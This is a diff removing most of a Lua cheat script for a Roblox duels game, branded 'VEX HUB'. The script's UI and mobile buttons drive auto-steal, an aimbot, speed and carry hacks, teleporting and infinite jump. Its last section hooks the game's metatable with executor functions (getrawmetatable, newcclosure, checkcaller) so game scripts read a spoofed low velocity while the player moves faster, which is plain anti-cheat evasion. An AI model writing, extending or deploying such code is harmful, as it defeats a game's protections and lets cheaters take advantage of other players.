-        InfiniteJump = "infJump", KickWarning = "kickWarn", FastestSteal = "fastSteal",
-        BrainrotL = "brLeft", BrainrotR = "brRight", RemoveAccessories = "removeAcc", ShinyGraphics = "shiny",
-    }
-    for name, key in pairs(map) do
-        if not VisualSetters[name] then
-            VisualSetters[name] = function(on)
-                local f = Vex.silent and Vex.silent[key]
-                if f then f(on == true) end
-            end
-        end
-    end
-    _G._KRIXAutoStealSet = function(on)
-        local f = Vex.silent and Vex.silent.autoSteal
-        if f then f(on == true) end
-    end
-    _G._VynxRefreshAutoSteal = function()
-        local f = Vex.silent and Vex.silent.autoSteal
-        if f then f(Enabled.AutoSteal == true) end
-    end
-end
-
--- Spd.Refresh visual sync
-Spd.Refresh = function()
-    local n, c = Spd.Values()
-    NORMAL_SPEED = n
-    CARRY_SPEED  = c
-    LAGGER_SPEED = tonumber(_G.LaggerSpeed_Normal) or LAGGER_SPEED
-    _G.NormalSpeedActive = (Spd.family == "normal")
-    _G.LaggerSpeedActive = (Spd.family == "lagger")
-    _G.DesyncSpeedActive = (Spd.family == "custom")
-    if _G._VexDuelsSyncMobileSpeedBtns then pcall(_G._VexDuelsSyncMobileSpeedBtns) end
-end
-_G._VexDuelsRefreshSpeedModes = Spd.Refresh
-
--- minimize + drag
-minimizeButton.MouseButton1Click:Connect(function()
-    setVisible(false)
-end)
-
-local dragging, dragStart, startPosition
-header.InputBegan:Connect(function(input)
-    if _G._VynxUILocked then return end
-    if input.UserInputType ~= Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.Touch then
-        return
-    end
-    dragging = true
-    dragStart = input.Position
-    startPosition = root.Position
-    tween(rootScale, { Scale = uiBaseScale() * 1.015 }, MEDIUM)
-    input.Changed:Connect(function()
-        if input.UserInputState == Enum.UserInputState.End then
-            dragging = false
-            tween(rootScale, { Scale = uiBaseScale() }, POP)
-        end
-    end)
-end)
-track(UserInputService.InputChanged:Connect(function(input)
-    if not dragging then return end
-    if input.UserInputType ~= Enum.UserInputType.MouseMovement and input.UserInputType ~= Enum.UserInputType.Touch then
-        return
-    end
-    local delta = input.Position - dragStart
-    root.Position = UDim2.new(
-        startPosition.X.Scale, startPosition.X.Offset + delta.X,
-        startPosition.Y.Scale, startPosition.Y.Offset + delta.Y
-    )
-end))
-
--- keybind dispatcher
-track(UserInputService.InputBegan:Connect(function(input, processed)
-    if processed or Vex.listening or _G._VexDuelsKeyCaptureActive() then return end
-    if input.UserInputType ~= Enum.UserInputType.Keyboard and not _isGamepadInput(input) then return end
-    if input.KeyCode == Keybinds.UIToggle or (Keybinds.UIToggle == Enum.KeyCode.Unknown and input.KeyCode == Enum.KeyCode.RightShift) then
-        setVisible(not Vex.visible)
-        return
-    end
-    for _, bind in ipairs(Vex.binds) do
-        if bind.key and bind.key == input.KeyCode then
-            bind.callback()
-        end
-    end
-end))
-
--- FPS / ping + rim rotation
-local statsTimer, frames = 0, 0
-track(RunService.Heartbeat:Connect(function(deltaTime)
-    rimGradient.Rotation = (rimGradient.Rotation + deltaTime * 45) % 360
-    frames += 1
-    statsTimer += deltaTime
-    if statsTimer < 0.5 then return end
-    local fps = math.floor(frames / statsTimer + 0.5)
-    local ok, ping = pcall(function()
-        return math.floor(StatsService.Network.ServerStatsItem["Data Ping"]:GetValue() + 0.5)
-    end)
-    if Vex.config.showStats ~= false then
-        statsLabel.Text = string.format("%d FPS  ·  %s ms", fps, ok and tostring(ping) or "--")
-    end
-    statsTimer, frames = 0, 0
-end))
-
-selectTab("SPEED", true)
-setVisible(true)
-
--- ═══════════════════════════════════════════════════════════════════════════════
--- AUTO-GRAB / STEAL PROGRESS HUD (matched to VexUI)
--- ═══════════════════════════════════════════════════════════════════════════════
-do
-    local pb = create("Frame", {
-        Name = "VexStealBar",
-        Size = UDim2.fromOffset(280, 52),
-        Position = UDim2.new(0.5, -140, 0, 18),
-        BackgroundColor3 = Color3.fromRGB(14, 14, 16),
-        BackgroundTransparency = 0.15,
-        BorderSizePixel = 0,
-        ZIndex = 50,
-    }, screenGui)
-    addCorner(pb, 12)
-    addStroke(pb, THEME.stroke, 1, 0.45)
-    addGloss(pb, 12, 0.92)
-
-    local pctMiniLbl = create("TextLabel", {
-        Size = UDim2.new(0, 48, 0, 18),
-        Position = UDim2.fromOffset(12, 6),
-        BackgroundTransparency = 1,
-        Text = "0%",
-        TextSize = 12,
-        Font = Enum.Font.GothamBlack,
-        TextColor3 = THEME.text,
-        TextXAlignment = Enum.TextXAlignment.Left,
-        ZIndex = 54,
-    }, pb)
-
-    local sbFps = create("TextLabel", {
-        Size = UDim2.new(0, 70, 0, 14),
-        Position = UDim2.new(1, -82, 0, 6),
-        BackgroundTransparency = 1,
-        Text = "FPS: --",
-        TextSize = 10,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.subText,
-        TextXAlignment = Enum.TextXAlignment.Right,
-        ZIndex = 54,
-    }, pb)
-
-    local sbMode = create("TextLabel", {
-        Size = UDim2.new(1, -24, 0, 14),
-        Position = UDim2.fromOffset(12, 22),
-        BackgroundTransparency = 1,
-        Text = "NORMAL  ·  62 RADIUS",
-        TextSize = 10,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.subText,
-        TextXAlignment = Enum.TextXAlignment.Left,
-        ZIndex = 54,
-    }, pb)
-
-    local pt = create("Frame", {
-        Name = "StealBarTrack",
-        Size = UDim2.new(1, -18, 0, 8),
-        Position = UDim2.new(0, 9, 1, -14),
-        BackgroundColor3 = Color3.fromRGB(28, 28, 32),
-        BorderSizePixel = 0,
-        ZIndex = 51,
-        ClipsDescendants = true,
-    }, pb)
-    addCorner(pt, 4)
-
-    local ProgressBarFill = create("Frame", {
-        Name = "Fill",
-        Size = UDim2.fromScale(0, 1),
-        BackgroundColor3 = THEME.accent,
-        BorderSizePixel = 0,
-        ZIndex = 52,
-    }, pt)
-    addCorner(ProgressBarFill, 4)
-    create("UIGradient", {
-        Color = ColorSequence.new({
-            ColorSequenceKeypoint.new(0, Color3.fromRGB(160, 160, 160)),
-            ColorSequenceKeypoint.new(0.5, Color3.fromRGB(255, 255, 255)),
-            ColorSequenceKeypoint.new(1, Color3.fromRGB(160, 160, 160)),
-        }),
-    }, ProgressBarFill)
-
-    -- drag HUD
-    do
-        local d, ds, sp, active
-        pb.InputBegan:Connect(function(input)
-            if _G._VynxUILocked then return end
-            if input.UserInputType == Enum.UserInputType.MouseButton1
-                or input.UserInputType == Enum.UserInputType.Touch then
-                d = true; ds = input.Position; sp = pb.Position; active = input
-            end
-        end)
-        UserInputService.InputChanged:Connect(function(input)
-            if not d then return end
-            if input.UserInputType == Enum.UserInputType.MouseMovement
-                or (input.UserInputType == Enum.UserInputType.Touch and input == active) then
-                local delta = input.Position - ds
-                pb.Position = UDim2.new(sp.X.Scale, sp.X.Offset + delta.X, sp.Y.Scale, sp.Y.Offset + delta.Y)
-            end
-        end)
-        UserInputService.InputEnded:Connect(function(input)
-            if not d then return end
-            if input.UserInputType == Enum.UserInputType.MouseButton1
-                or input.UserInputType == Enum.UserInputType.Touch then
-                d = false; active = nil
-                local p = pb.Position
-                _G._VlPbPos = {p.X.Scale, p.X.Offset, p.Y.Scale, p.Y.Offset}
-                if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-            end
-        end)
-    end
-    if type(_G._VlPbPos) == "table" and #_G._VlPbPos == 4 then
-        pcall(function()
-            pb.Position = UDim2.new(_G._VlPbPos[1], _G._VlPbPos[2], _G._VlPbPos[3], _G._VlPbPos[4])
-        end)
-    end
-
-    _G._VynxApplyStealBarPos = function()
-        local sp = _G._VlPbPos
-        if type(sp) == "table" and #sp == 4 then
-            pcall(function() pb.Position = UDim2.new(sp[1], sp[2], sp[3], sp[4]) end)
-        end
-    end
-
-    local function sbModeText()
-        local mode = tostring(_G._VynxAutoStealMode or "Normal")
-        local label = (mode == "Grab" or mode == "0.5 Grab") and "0.5 GRAB" or string.upper(mode)
-        local radius = (mode == "Semi") and (_G._VynxStealRadiusSemi or 8.7) or (_G._VynxStealRadiusNormal or 62)
-        return string.format("%s  ·  %.0f RADIUS", label, radius)
-    end
-
-    task.spawn(function()
-        while not hubStale() and pb.Parent do
-            local fps = 0
-            pcall(function()
-                fps = math.floor(1 / RunService.RenderStepped:Wait())
-            end)
-            sbFps.Text = string.format("FPS: %d", fps)
-            sbMode.Text = sbModeText()
-            task.wait(0.4)
-        end
-    end)
-
-    _G.StealBar = {
-        SetProgress = function(v)
-            v = math.clamp(tonumber(v) or 0, 0, 1)
-            ProgressBarFill.Size = UDim2.fromScale(v, 1)
-            ProgressBarFill.BackgroundColor3 = _G._VexDuelsAccent or THEME.accent
-            pctMiniLbl.Text = math.floor(v * 100 + 0.5) .. "%"
-        end,
-        SetState = function() end,
-        Reset = function()
-            ProgressBarFill.Size = UDim2.fromScale(0, 1)
-            pctMiniLbl.Text = "0%"
-        end,
-    }
-end
-
--- ═══════════════════════════════════════════════════════════════════════════════
--- MOBILE BUTTONS (matched to VexUI glass style)
--- ═══════════════════════════════════════════════════════════════════════════════
-do
-    _G._VynxMobileBtnScale = _G._VynxMobileBtnScale or 1.20
-    local function _bsize()
-        return math.clamp(_G._VynxMobileBtnScale or 1.0, 0.7, 2.0) * DEVICE_UI_SCALE
-    end
-
-    local MB_BASE_W, MB_BASE_H = 64, 50
-    local MB_BASE_GX, MB_BASE_GY = 72, 58
-
-    local mobileFrame = create("Frame", {
-        Name = "VezyMobileButtons",
-        Size = UDim2.fromOffset(1, 1),
-        Position = UDim2.new(1, -20, 0.5, 0),
-        AnchorPoint = Vector2.new(1, 0.5),
-        BackgroundTransparency = 1,
-        Active = false,
-        Selectable = false,
-        ZIndex = 100,
-    }, screenGui)
-    _G._VezyMobileButtonsFrame = mobileFrame
-
-    local MOBILE_LAYOUT_VERSION = 7
-    if _G._VynxMobileAppliedLayoutVersion ~= MOBILE_LAYOUT_VERSION then
-        _G._VezyMobileBtnPos = nil
-        _G._VynxMobileAppliedLayoutVersion = MOBILE_LAYOUT_VERSION
-    end
-
-    local mobileBtnDefs = {
-        {name = "AUTO\nLEFT",    key = "autoLeft",    col = 0, row = 0},
-        {name = "DROP",          key = "drop",        col = 1, row = 0},
-        {name = "CUSTOM\nCARRY", key = "customCarry", col = 2, row = 0},
-        {name = "AUTO\nRIGHT",   key = "autoRight",   col = 0, row = 1},
-        {name = "AIMBOT",        key = "batLock",     col = 1, row = 1},
-        {name = "CUSTOM\nSPEED", key = "customSpeed", col = 2, row = 1},
-        {name = "CARRY\nSPEED",  key = "carry",       col = 0, row = 2},
-        {name = "TP DOWN",       key = "tpDown",      col = 1, row = 2},
-        {name = "LAGGER\nSPEED", key = "laggerSpeed", col = 0, row = 3},
-    }
-
-    local mobileButtonRefs = {}
-    local shownKeys = {}
-
-    local function rebuildMobile()
-        for _, ch in ipairs(mobileFrame:GetChildren()) do
-            if ch:IsA("TextButton") then ch:Destroy() end
-        end
-        mobileButtonRefs = {}
-
-        local s = _bsize()
-        local MB_W = math.floor(MB_BASE_W * s + 0.5)
-        local MB_H = math.floor(MB_BASE_H * s + 0.5)
-        local MB_GX = math.floor(MB_BASE_GX * s + 0.5)
-        local MB_GY = math.floor(MB_BASE_GY * s + 0.5)
-
-        local maxCol, maxRow = 0, 0
-        for _, def in ipairs(mobileBtnDefs) do
-            maxCol = math.max(maxCol, def.col)
-            maxRow = math.max(maxRow, def.row)
-        end
-        local fullW = MB_GX * maxCol + MB_W
-        local fullH = MB_GY * maxRow + MB_H
-        mobileFrame.Size = UDim2.fromOffset(fullW, fullH)
-
-        for _, def in ipairs(mobileBtnDefs) do
-            if shownKeys[def.key] == false then continue end
-            local btn = create("TextButton", {
-                Name = def.key,
-                Size = UDim2.fromOffset(MB_W, MB_H),
-                Position = UDim2.fromOffset(def.col * MB_GX, def.row * MB_GY),
-                BackgroundColor3 = Color3.fromRGB(16, 16, 18),
-                BackgroundTransparency = 0.12,
-                AutoButtonColor = false,
-                Text = def.name,
-                TextSize = math.max(9, math.floor(11 * s)),
-                Font = Enum.Font.GothamBold,
-                TextColor3 = THEME.text,
-                TextWrapped = true,
-                ZIndex = 101,
-            }, mobileFrame)
-            addCorner(btn, 12)
-            local st = addStroke(btn, THEME.stroke, 1, 0.4)
-            addGloss(btn, 12, 0.9)
-            local sc = create("UIScale", { Scale = 1 }, btn)
-
-            local ref = { btn = btn, stroke = st, active = false, key = def.key }
-            mobileButtonRefs[def.key] = ref
-
-            -- restore saved pos
-            local saved = _G._VezyMobileBtnPos and _G._VezyMobileBtnPos[def.key]
-            if type(saved) == "table" and #saved == 4 then
-                btn.Position = UDim2.new(saved[1], saved[2], saved[3], saved[4])
-            end
-
-            local function setState(on)
-                ref.active = on and true or false
-                if on then
-                    tween(btn, { BackgroundColor3 = THEME.accent, TextColor3 = Color3.fromRGB(12, 12, 12) }, FAST)
-                    tween(st, { Color = THEME.accent, Transparency = 0.15 }, FAST)
-                else
-                    tween(btn, { BackgroundColor3 = Color3.fromRGB(16, 16, 18), TextColor3 = THEME.text }, FAST)
-                    tween(st, { Color = THEME.stroke, Transparency = 0.4 }, FAST)
-                end
-            end
-            ref.setState = setState
-
-            -- drag
-            local draggingBtn, dStart, sPos
-            btn.InputBegan:Connect(function(input)
-                if _G._VynxUILocked then return end
-                if input.UserInputType == Enum.UserInputType.MouseButton1
-                    or input.UserInputType == Enum.UserInputType.Touch then
-                    draggingBtn = true
-                    ref.moved = false
-                    dStart = input.Position
-                    sPos = btn.Position
-                    tween(sc, { Scale = 0.94 }, FAST)
-                end
-            end)
-            UserInputService.InputChanged:Connect(function(input)
-                if not draggingBtn then return end
-                if input.UserInputType == Enum.UserInputType.MouseMovement
-                    or input.UserInputType == Enum.UserInputType.Touch then
-                    local delta = input.Position - dStart
-                    if delta.Magnitude > 10 then ref.moved = true end
-                    if ref.moved then
-                        btn.Position = UDim2.new(sPos.X.Scale, sPos.X.Offset + delta.X, sPos.Y.Scale, sPos.Y.Offset + delta.Y)
-                    end
-                end
-            end)
-            UserInputService.InputEnded:Connect(function(input)
-                if not draggingBtn then return end
-                if input.UserInputType == Enum.UserInputType.MouseButton1
-                    or input.UserInputType == Enum.UserInputType.Touch then
-                    draggingBtn = false
-                    tween(sc, { Scale = 1 }, POP)
-                    if ref.moved then
-                        local p = btn.Position
-                        _G._VezyMobileBtnPos = _G._VezyMobileBtnPos or {}
-                        _G._VezyMobileBtnPos[def.key] = {p.X.Scale, p.X.Offset, p.Y.Scale, p.Y.Offset}
-                        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-                    end
-                end
-            end)
-
-            btn.MouseButton1Click:Connect(function()
-                if ref.moved then ref.moved = false; return end  -- it was a drag, not a tap
-                Vex.playSfx("click")
-                if def.key == "carry" then
-                    Spd.Button("normal", true)
-                elseif def.key == "laggerSpeed" then
-                    Spd.Button("lagger", false)
-                elseif def.key == "customSpeed" then
-                    Spd.Button("custom", false)
-                elseif def.key == "customCarry" then
-                    Spd.Button("custom", true)
-                elseif def.key == "tpDown" then
-                    if _G._VynxRunTPDown then pcall(_G._VynxRunTPDown) end
-                    setState(true)
-                    task.delay(0.15, function() setState(false) end)
-                elseif def.key == "drop" then
-                    if runDropBrainrot then task.spawn(runDropBrainrot) end
-                    setState(true)
-                    task.delay(0.15, function() setState(false) end)
-                elseif def.key == "batLock" then
-                    local newOn = not (_G._VezyBatAimbotOn or false)
-                    if Vex.flips and Vex.flips.autoBat then
-                        -- go through the real toggle so the switch, flags and aimbot all stay in sync
-                        pcall(Vex.flips.autoBat, newOn)
-                    else
-                        _G._VezyBatAimbotOn = newOn
-                        autoBatToggled = newOn
-                        if newOn then
-                            if _G.VezyStartBatAimbotDispatch then pcall(_G.VezyStartBatAimbotDispatch)
-                            elseif _G.VezyStartBatAimbot then pcall(_G.VezyStartBatAimbot) end
-                        else
-                            if _G.VezyStopBatAimbot then pcall(_G.VezyStopBatAimbot) end
-                        end
-                    end
-                    setState(_G._VezyBatAimbotOn == true)
-                elseif def.key == "autoLeft" then
-                    if _G._VynxMobileAutoLeft then pcall(_G._VynxMobileAutoLeft) end
-                elseif def.key == "autoRight" then
-                    if _G._VynxMobileAutoRight then pcall(_G._VynxMobileAutoRight) end
-                end
-                if _G._VexDuelsSyncMobileSpeedBtns then pcall(_G._VexDuelsSyncMobileSpeedBtns) end
-            end)
-        end
-    end
-
-    local function setMobileBtnState(key, on)
-        local ref = mobileButtonRefs[key]
-        if ref and ref.setState then ref.setState(on) end
-    end
-
-    _G._VexDuelsSyncMobileSpeedBtns = function()
-        local want = {
-            carry       = (Spd.family == "normal") and Spd.carry,
-            customSpeed = (Spd.family == "custom") and not Spd.carry,
-            customCarry = (Spd.family == "custom") and Spd.carry,
-            laggerSpeed = (Spd.family == "lagger") and not Spd.carry,
-            batLock     = _G._VezyBatAimbotOn == true,
-        }
-        for key, on in pairs(want) do
-            setMobileBtnState(key, on)
-        end
-    end
-
-    local function apState()
-        local ap = _G._AutoPath
-        return (ap and ap.L) == true, (ap and ap.R) == true
-    end
-    local function syncAutoBtns()
-        local l, r = apState()
-        setMobileBtnState("autoLeft", l)
-        setMobileBtnState("autoRight", r)
-    end
-    _G._VynxMobileAutoLeft = function()
-        if _G._VynxToggleAutoLeft then pcall(_G._VynxToggleAutoLeft) end
-        syncAutoBtns()
-    end
-    _G._VynxMobileAutoRight = function()
-        if _G._VynxToggleAutoRight then pcall(_G._VynxToggleAutoRight) end
-        syncAutoBtns()
-    end
-    task.spawn(function()
-        while not hubStale() do
-            pcall(syncAutoBtns)
-            pcall(function()
-                setMobileBtnState("batLock", _G._VezyBatAimbotOn == true)
-            end)
-            task.wait(0.25)
-        end
-    end)
-
-    _G._VynxApplyMobileBtnScale = function()
-        rebuildMobile()
-        if _G._VexDuelsSyncMobileSpeedBtns then pcall(_G._VexDuelsSyncMobileSpeedBtns) end
-    end
-    _G._VynxRefreshMobileButtons = rebuildMobile
-    _G._VynxResetMobileBtnPos = function()
-        _G._VezyMobileBtnPos = {}
-        rebuildMobile()
-    end
-    _G._VynxSetMobileButtonShown = function(key, on)
-        shownKeys[key] = on and true or false
-        rebuildMobile()
-    end
-
-    rebuildMobile()
-    if not isMobile then
-        mobileFrame.Visible = false
-    end
-end
-
-shared.Vex = Vex
-print("[VEX] UI loaded — VexUI shell with original logic hooks")
-
--- ===== SPEED LABEL / HEAD TAG (Vex-branded) =====
-;(function()
-    local Players     = game:GetService("Players")
-    local RunService  = game:GetService("RunService")
-    local LP          = Players.LocalPlayer
-
-    local VEXDUELS_COLOR   = Color3.fromRGB(255, 255, 255)
-    local DISCORD_TEXT  = "VEX HUB"
-
-    local selfSpeedLabel = nil
-    local otherLabels = {}
-
-    local function buildSelfTag(char)
-        if not char then return end
-        local head = char:FindFirstChild("Head") or char:WaitForChild("Head", 5)
-        if not head then return end
-        local old = head:FindFirstChild("VexDuelsHeadBB")
-        if old then old:Destroy() end
-
-        local bb = Instance.new("BillboardGui", head)
-        bb.Name = "VexDuelsHeadBB"
-        bb.Size = UDim2.fromScale(4.6, 1.4)
-        bb.StudsOffset = Vector3.new(0, 1.9, 0)
-        bb.AlwaysOnTop = true
-        bb.ResetOnSpawn = false
-        bb.LightInfluence = 0
-        bb.MaxDistance = 150
-
-        local disc = Instance.new("TextLabel", bb)
-        disc.Name = "Discord"
-        disc.Size = UDim2.new(1, 0, 0.46, 0)
-        disc.BackgroundTransparency = 1
-        disc.Text = DISCORD_TEXT
-        disc.Font = Enum.Font.GothamBlack
-        disc.TextScaled = true
-        disc.TextColor3 = VEXDUELS_COLOR
-        disc.TextStrokeTransparency = 0
-        disc.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
-        local dcon = Instance.new("UITextSizeConstraint", disc)
-        dcon.MinTextSize = 6
-        dcon.MaxTextSize = 15
-
-        local val = Instance.new("TextLabel", bb)
-        val.Name = "Speed"
-        val.Size = UDim2.new(1, 0, 0.46, 0)
-        val.Position = UDim2.new(0, 0, 0.54, 0)
-        val.BackgroundTransparency = 1
-        val.Text = "0"
-        val.Font = Enum.Font.GothamBlack
-        val.TextScaled = true
-        val.TextColor3 = VEXDUELS_COLOR
-        val.TextStrokeTransparency = 0
-        val.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
-        local vcon = Instance.new("UITextSizeConstraint", val)
-        vcon.MinTextSize = 6
-        vcon.MaxTextSize = 15
-
-        selfSpeedLabel = val
-    end
-
-    local function buildOtherTag(player)
-        local char = player.Character
-        if not char then return end
-        local head = char:FindFirstChild("Head")
-        if not head then return end
-        local old = head:FindFirstChild("VexDuelsSpeedBB")
-        if old then old:Destroy() end
-
-        local hum = char:FindFirstChildOfClass("Humanoid")
-        if hum then
-            pcall(function()
-                hum.DisplayDistanceType = Enum.HumanoidDisplayDistanceType.None
-                hum.NameDisplayDistance = 0
-                hum.HealthDisplayDistance = 0
-            end)
-        end
-
-        local bb = Instance.new("BillboardGui", head)
-        bb.Name = "VexDuelsSpeedBB"
-        bb.Size = UDim2.fromScale(2.5, 1.02)
-        bb.StudsOffset = Vector3.new(0, 2.6, 0)
-        bb.AlwaysOnTop = true
-        bb.ResetOnSpawn = false
-        bb.LightInfluence = 0
-        bb.MaxDistance = 220
-
-        local val = Instance.new("TextLabel", bb)
-        val.Name = "Speed"
-        val.Size = UDim2.new(1, 0, 1, 0)
-        val.BackgroundTransparency = 1
-        val.Text = "0"
-        val.Font = Enum.Font.GothamBlack
-        val.TextScaled = true
-        val.TextColor3 = VEXDUELS_COLOR
-        val.TextStrokeTransparency = 0
-        val.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
-        local con = Instance.new("UITextSizeConstraint", val)
-        con.MinTextSize = 7
-        con.MaxTextSize = 21
-
-        otherLabels[player] = val
-    end
-
-    local function watchPlayer(player)
-        if player == LP then return end
-        if player.Character then task.spawn(function() task.wait(0.3); pcall(buildOtherTag, player) end) end
-        player.CharacterAdded:Connect(function()
-            task.wait(0.4)
-            pcall(buildOtherTag, player)
-        end)
-    end
-
-    for _, player in ipairs(Players:GetPlayers()) do watchPlayer(player) end
-    Players.PlayerAdded:Connect(watchPlayer)
-    Players.PlayerRemoving:Connect(function(player) otherLabels[player] = nil end)
-
-    if LP.Character then
-        task.spawn(function() task.wait(0.3); pcall(buildSelfTag, LP.Character) end)
-    end
-    LP.CharacterAdded:Connect(function(char)
-        task.wait(0.3)
-        pcall(buildSelfTag, char)
-    end)
-
-    task.spawn(function()
-        while task.wait(1) do
-            local char = LP.Character
-            local head = char and char:FindFirstChild("Head")
-            if head and not head:FindFirstChild("VexDuelsHeadBB") then
-                pcall(buildSelfTag, char)
-            end
-            for _, player in ipairs(Players:GetPlayers()) do
-                if player ~= LP then
-                    local pc = player.Character
-                    local ph = pc and pc:FindFirstChild("Head")
-                    if ph and not ph:FindFirstChild("VexDuelsSpeedBB") then
-                        pcall(buildOtherTag, player)
-                    elseif pc then
-                        local phum = pc:FindFirstChildOfClass("Humanoid")
-                        if phum and phum.DisplayDistanceType ~= Enum.HumanoidDisplayDistanceType.None then
-                            pcall(function()
-                                phum.DisplayDistanceType = Enum.HumanoidDisplayDistanceType.None
-                                phum.NameDisplayDistance = 0
-                                phum.HealthDisplayDistance = 0
-                            end)
-                        end
-                    end
-                end
-            end
-        end
-    end)
-
-    local smoothed = 0
-    RunService.RenderStepped:Connect(LPH_NO_VIRTUALIZE(function(deltaTime)
-        if selfSpeedLabel and selfSpeedLabel.Parent then
-            local char = LP.Character
-            local hrp = char and char:FindFirstChild("HumanoidRootPart")
-            local humanoid = char and char:FindFirstChildOfClass("Humanoid")
-            if hrp then
-                local routing = (_G._VexDuelsAutoPathActive and _G._VexDuelsAutoPathActive()) or false
-                local aimbotting = (_G._VexDuelsGetAimbotSpeed and _G._VexDuelsGetAimbotSpeed()) ~= nil
-                if humanoid and not routing and not aimbotting
-                    and humanoid.MoveDirection.Magnitude == 0 then
-                    smoothed = 0
-                    selfSpeedLabel.Text = "0"
-                else
-                    local vel = hrp.AssemblyLinearVelocity
-                    local horizontal = Vector3.new(vel.X, 0, vel.Z).Magnitude
-
-                    local ceiling = 0
-                    if not routing then
-                        ceiling = tonumber(_G._VexDuelsGetSpeed and _G._VexDuelsGetSpeed()) or 0
-                        if ceiling > 0 then
-                            horizontal = math.min(horizontal, ceiling)
-                            smoothed = math.min(smoothed, ceiling)
-                        end
-                    end
-
-                    local step = math.clamp(deltaTime or 1 / 60, 1 / 240, 1 / 15)
-                    local response = (horizontal > smoothed) and 14 or 2.2
-                    smoothed = smoothed + (horizontal - smoothed) * (1 - math.exp(-response * step))
-                    if ceiling > 0 and smoothed >= ceiling * 0.9 then smoothed = ceiling end
-                    if smoothed < 0.15 then smoothed = 0 end
-                    selfSpeedLabel.Text = string.format("%d", math.floor(smoothed + 0.5))
-                end
-            end
-        end
-
-        local SPEED_TAG_NEAR = 24
-        local SPEED_TAG_FAR  = 160
-        local SPEED_TAG_MAX  = 1.9
-        local speedTagCam = workspace.CurrentCamera
-        local camCF = speedTagCam and speedTagCam.CFrame
-
-        for player, label in pairs(otherLabels) do
-            if label and label.Parent then
-                local pc = player.Character
-                local prp = pc and pc:FindFirstChild("HumanoidRootPart")
-                if prp then
-                    local vel = prp.AssemblyLinearVelocity or prp.Velocity
-                    label.Text = string.format("%d", math.floor(Vector3.new(vel.X, 0, vel.Z).Magnitude + 0.5))
-
-                    local bb = label.Parent
-                    if camCF and bb and bb:IsA("BillboardGui") then
-                        local dist = (camCF.Position - prp.Position).Magnitude
-                        local grow = math.clamp(dist / SPEED_TAG_NEAR, 1, SPEED_TAG_FAR / SPEED_TAG_NEAR)
-                        grow = math.min(grow, SPEED_TAG_MAX)
-                        bb.Size = UDim2.fromScale(2.5 * grow, 1.02 * grow)
-                    end
-                end
-            else
-                otherLabels[player] = nil
-            end
-        end
-    end))
-
-    _G._VexDuelsHeadTagColor = VEXDUELS_COLOR
-    _G._VexDuelsDiscordText = DISCORD_TEXT
-
-    _G._VexDuelsSetTagColor = function(c)
-        if typeof(c) ~= "Color3" then return end
-        VEXDUELS_COLOR = c
-        _G._VexDuelsHeadTagColor = c
-        if selfSpeedLabel and selfSpeedLabel.Parent then
-            selfSpeedLabel.TextColor3 = c
-            local disc = selfSpeedLabel.Parent:FindFirstChild("Discord")
-            if disc then disc.TextColor3 = c end
-        end
-        for _, label in pairs(otherLabels) do
-            if label and label.Parent then label.TextColor3 = c end
-        end
-    end
-    if _G._VexDuelsAccent then pcall(_G._VexDuelsSetTagColor, _G._VexDuelsAccent) end
-end)()
-
--- ===== RESTORED FROM VEXDUELS: FakeSpeed/VelHijack, InfJump, NoPlayerCollision, AutoSpeed, AntiRagdoll =====
-;(function()
-
-    _G._VexDuelsFakeSpeed = tonumber(_G._VexDuelsFakeSpeed) or 16
-
-    local HIJACK = _G._VelHijackStore
-    if type(HIJACK) ~= "table" then
-        HIJACK = { v = Vector3.zero }
-        _G._VelHijackStore = HIJACK
-    end
-    HIJACK.v = Vector3.zero
-
-    local LP = LocalPlayer
-
-    if not _G._VelHijackInstalled then
-        local ok = pcall(function()
-            local _mt = getrawmetatable(game)
-            setreadonly(_mt, false)
-
-            local _oi = _mt.__index
-            local _on = _mt.__newindex
-
-            local function isOurRoot(t, k)
-                local _tk = tostring(k)
-                if _tk ~= "AssemblyLinearVelocity" and _tk ~= "Velocity" then return false end
-                if typeof(t) ~= "Instance" or not t:IsA("BasePart") then return false end
-                local _tn = t.Name
-                if _tn ~= "HumanoidRootPart" and _tn ~= "Torso" and _tn ~= "UpperTorso" then return false end
-                local char = LP.Character
-                return char ~= nil and t:IsDescendantOf(char)
-            end
-
-            _mt.__index = newcclosure(LPH_NO_VIRTUALIZE(function(t, k)
-                if not checkcaller() then
-                    local good, mine = pcall(isOurRoot, t, k)
-                    if good and mine then return HIJACK.v end
-                end
-                return _oi(t, k)
-            end))
-
-            _mt.__newindex = newcclosure(LPH_NO_VIRTUALIZE(function(t, k, v)
-                if not checkcaller() then
-                    local good, mine = pcall(isOurRoot, t, k)
-                    if good and mine then
-                        HIJACK.v = v
-                        return
-                    end
-                end
-                return _on(t, k, v)
-            end))
-
-            setreadonly(_mt, true)
-        end)
-        _G._VelHijackInstalled = ok
-    end
-
-    local _r = Random.new()
-    local _acc = 0
-
-    local function _gc()
-        local c = LP.Character
-        if not c then return nil, nil, nil end
-        local h = c:FindFirstChildOfClass("Humanoid")
-        local r = c:FindFirstChild("HumanoidRootPart")
-        if h and h.Health > 0 and r then return c, h, r end
-        return nil, nil, nil
-    end
-
-    RunService.PreSimulation:Connect(function(dt)
-        _acc = _acc + dt
-        if _acc < 0.016 then return end
-        _acc = 0
-
-        local c, h, r = _gc()
-        if not c or not h or not r then return end
-
-        local st = h:GetState()
-        if h.PlatformStand
-            or st == Enum.HumanoidStateType.Physics
-            or st == Enum.HumanoidStateType.Ragdoll
-            or st == Enum.HumanoidStateType.FallingDown then
-            HIJACK.v = Vector3.new(0, r.AssemblyLinearVelocity.Y, 0)
-            return
-        end
-
-        local m = h.MoveDirection
-        if m.Magnitude > 0.05 then
-            pcall(function()
-                if r.SetNetworkOwner then r:SetNetworkOwner(LP) end
-            end)
-
-            local u    = m.Unit
-            local fake = tonumber(_G._VexDuelsFakeSpeed) or 16
-            local real = math.clamp(tonumber(_G._VexDuelsGetSpeed and _G._VexDuelsGetSpeed()) or 0, 0, 10000)
-            local jx   = _r:NextNumber(-0.003, 0.003)
-            local jz   = _r:NextNumber(-0.003, 0.003)
-            local y    = r.AssemblyLinearVelocity.Y
-
-            HIJACK.v = Vector3.new(u.X * fake + jx, y, u.Z * fake + jz)
